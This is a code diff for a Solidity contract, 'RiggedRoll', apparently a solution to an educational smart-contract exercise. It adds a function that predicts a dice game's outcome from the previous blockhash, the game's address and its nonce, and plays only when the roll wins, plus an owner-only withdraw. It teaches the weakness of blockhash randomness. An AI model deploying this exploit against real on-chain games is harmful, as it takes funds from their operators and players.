@@ -11,6 +11,9 @@ contract RiggedRoll is Ownable {
     /////////////////
 
     // Errors go here...
+    error NotEnoughETH(uint256 required, uint256 available);
+    error NotWinningRoll(uint256 roll);
+    error InsufficientBalance(uint256 requested, uint256 available);
 
     //////////////////////
     /// State Variables //
@@ -30,5 +33,28 @@ contract RiggedRoll is Ownable {
     /// Functions /////
     ///////////////////
 
+    function riggedRoll() external {
+        uint256 required = 0.002 ether;
+        uint256 available = address(this).balance;
+        if (required > available) revert NotEnoughETH(required, available);
+
+        uint256 nonce = diceGame.nonce();
+        bytes32 prevHash = blockhash(block.number - 1);
+        bytes32 hash =  keccak256(abi.encodePacked(prevHash, address(diceGame), nonce));
+        uint256 roll = uint256(hash) % 16;
+
+        if (roll > 5) revert NotWinningRoll(roll);
+
+        diceGame.rollTheDice{value: required}();
+    }
+
+    function withdraw(address _addr, uint256 _amount) external onlyOwner{
+        uint256 available = address(this).balance;
+        if (_amount > available) revert InsufficientBalance(_amount, available);
+        (bool success ,) = payable(_addr).call{value: _amount}("");
+        require(success, "withdraw failed");
+    }
+
+    receive() external payable {}
     // Functions go here...
 }
